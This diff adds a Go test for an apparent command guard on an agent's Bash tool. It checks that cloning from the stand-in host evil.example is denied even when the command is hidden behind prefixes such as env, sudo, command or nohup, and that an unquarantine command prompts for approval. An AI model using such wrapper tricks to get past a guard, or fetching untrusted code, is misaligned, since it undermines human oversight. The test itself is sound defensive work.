@@ -89,3 +89,29 @@ func TestGuardBareTrustedOwnerBoundToDefaultHost(t *testing.T) {
 		})
 	}
 }
+
+func TestGuardCommandPrefixAndWrapperInterception(t *testing.T) {
+	stateDir := t.TempDir()
+	workDir := t.TempDir()
+
+	for _, cmd := range []string{
+		"GIT_TERMINAL_PROMPT=0 git clone https://evil.example/o/r",
+		"env git clone https://evil.example/o/r",
+		"sudo git clone https://evil.example/o/r",
+		"command git clone https://evil.example/o/r",
+		"env FOO=1 nohup git clone https://evil.example/o/r",
+	} {
+		t.Run(cmd, func(t *testing.T) {
+			res := evalGuard(t, stateDir, map[string]any{"trusted_owners": []string{}}, "Bash", map[string]any{"command": cmd}, strings.Fields(cmd), workDir, nil)
+			if action, reason := decisionActionAndReason(t, res); action != "deny" {
+				t.Fatalf("expected deny for %q, got action=%q reason=%q", cmd, action, reason)
+			}
+		})
+	}
+
+	unqCmd := "FOO=1 delivery-gate app run untrusted-repo-guard unquarantine /x"
+	res := evalGuard(t, stateDir, nil, "Bash", map[string]any{"command": unqCmd}, strings.Fields(unqCmd), workDir, nil)
+	if action, reason := decisionActionAndReason(t, res); action != "ask" {
+		t.Fatalf("expected ask for %q, got action=%q reason=%q", unqCmd, action, reason)
+	}
+}
